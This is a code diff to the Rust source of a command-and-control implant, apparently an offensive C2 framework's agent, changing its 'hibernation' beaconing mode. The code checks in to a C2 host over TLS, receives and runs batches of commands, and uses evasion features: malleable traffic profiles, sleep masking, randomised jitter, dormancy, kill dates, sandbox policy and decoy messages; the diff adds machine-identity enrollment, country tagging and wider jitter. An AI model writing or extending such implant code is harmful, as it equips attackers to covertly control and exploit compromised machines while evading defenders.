@@ -21,17 +21,17 @@
 //! ```text
 //! Agent Server
 //! │──── TLS connect ────────────────►│
-//! │──── ClientHello ────────────────►│  (hibernation_mode=true, task_batch_size=N)
+//! │──── ClientHello ────────────────►│ (hibernation_mode=true, task_batch_size=N)
 //! │◄─── [challenge if configured] ───│
 //! │──── [HMAC response] ────────────►│
 //! │◄─── SecuredCommand #1 ───────────│
 //! │──── CommandResponse #1 ─────────►│
-//! │    ...up to task_batch_size... │
+//! │ ...up to task_batch_size... │
 //! │◄─── SecuredCommand #N ───────────│
 //! │──── CommandResponse #N ─────────►│
 //! │◄─── [connection closed] ─────────│
-//! │  sleep(interval ± jitter) │
-//! │──── TLS connect ────────────────►│  (next cycle)
+//! │ sleep(interval ± jitter) │
+//! │──── TLS connect ────────────────►│ (next cycle)
 //! ```
 
 use crate::agent::handlers::{self, HandlerContext, RportfwdHandle};
@@ -70,12 +70,25 @@ pub async fn run_hibernation(
     let mut connect_failures: u32 = 0;
     let mut last_counter: u64 = 0;
 
+    // enrollment identity + optional country tag (same posture as the
+    // persistent agent; off unless configured).
+    let identity = crate::agent::identity::load(&config);
+    let country_tag = crate::agent::resolve_country(&config);
+    // Dependency system: manifest verification works in hibernation mode;
+    // ledger events stay in the local dep log (no persistent channel).
+    crate::agent::deps::wire_verify_key(&verify_key);
+
     // Reconnect backoff cap from the typed agent config (default 300 s).
     // Fetched once; the process-wide config is immutable after first access.
     // (Fully-qualified: the local `config: C2Config` shadows the accessor.)
     let backoff_cap_secs = crate::config::config().agent.backoff_cap_secs;
 
     loop {
+        // dormancy parks BEFORE the hibernation check-in; the
+        // hibernation protocol itself is unchanged (check-in is delayed,
+        // never re-shaped).
+        crate::agent::lifecycle::dormancy::park_if_dormant(config.kill_date).await;
+
         // ── Kill-date ─────────────────────────────────────────────────────
         if let Some(kill_ts) = config.kill_date {
             if chrono::Utc::now().timestamp() > kill_ts {
@@ -145,6 +158,10 @@ pub async fn run_hibernation(
             interfaces: crate::utils::get_network_interfaces(),
             hibernation_mode: true,
             task_batch_size: config.task_batch_size,
+            dep_report: crate::agent::deps::checkin_report(),
+            country: country_tag.clone(),
+            enroll_pubkey: identity.as_ref().map(|i| i.pubkey_b64()).unwrap_or_default(),
+            enroll_sig: String::new(),
         };
 
         if let Ok(j) = serde_json::to_vec(&hello) {
@@ -227,6 +244,38 @@ pub async fn run_hibernation(
             }
         }
 
+        // ── Optional enrollment challenge ───────────────────────────
+        // Servers that saw an enroll_pubkey challenge the machine identity
+        // right after the HMAC proof; old servers send nothing here.
+        if let Some(id) = &identity {
+            let read = tokio::time::timeout(
+                std::time::Duration::from_secs(5),
+                DataMolder::recv(&mut reader, &MalleableProfile::default()),
+            )
+            .await;
+            if let Ok(Ok(msg)) = read {
+                if let Ok(ch) = serde_json::from_slice::<crate::common::EnrollChallenge>(&msg) {
+                    match id.sign_enrollment(&ch.nonce, &config.build_id) {
+                        Ok(sig) => {
+                            let resp = crate::common::EnrollResponse {
+                                pubkey: id.pubkey_b64(),
+                                signature: sig,
+                            };
+                            if let Ok(data) = serde_json::to_vec(&resp) {
+                                let _ = tx.send(data).await;
+                                tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+                            }
+                        }
+                        Err(_) => {
+                            drop(writer_task);
+                            sleep_cycle(&mut config).await;
+                            continue;
+                        }
+                    }
+                }
+            }
+        }
+
         // ── Receive and execute task batch ────────────────────────────────
         // Read up to task_batch_size commands. The server closes the connection
         // after sending all queued tasks, so we also break on connection close.
@@ -291,6 +340,8 @@ pub async fn run_hibernation(
                 c2_host: config.c2_host.clone(),
                 tx: tx.clone(),
                 pivot_mgr: pivot_mgr.clone(),
+                verify_key,
+                build_id: config.build_id.clone(),
             };
 
             handlers::dispatch(&ctx, msg).await;
@@ -339,7 +390,17 @@ async fn sleep_cycle(config: &mut C2Config) {
         0
     };
 
-    let duration = std::time::Duration::from_millis(base_ms + jitter_ms);
+    // Config percentage jitter (agent.jitter_min_pct/jitter_max_pct) widens
+    // the wake interval ON TOP of the builder-baked ms jitter; 0/0 (the
+    // default) adds nothing.
+    let (pct_min, pct_max) = crate::config::config().agent.jitter_pct_bounds_ms(base_ms);
+    let pct_jitter_ms = if pct_max > 0 {
+        rand::thread_rng().gen_range(pct_min..=pct_max)
+    } else {
+        0
+    };
+
+    let duration = std::time::Duration::from_millis(base_ms + jitter_ms + pct_jitter_ms);
     *config = sleep_with_mask(config.clone(), duration).await;
 }
 
@@ -385,6 +446,13 @@ mod tests {
             guard_hour_end: 0,
             guard_no_system: false,
             auto_pivot_port: None,
+            country: String::new(),
+            enroll_mode: String::new(),
+            dead_drop: None,
+            update_health_timeout_secs: 60,
+            // Server-built configs never carry a builder-baked decoy override.
+            sandbox_policy: None,
+            decoy_message: None,
         }
     }
 
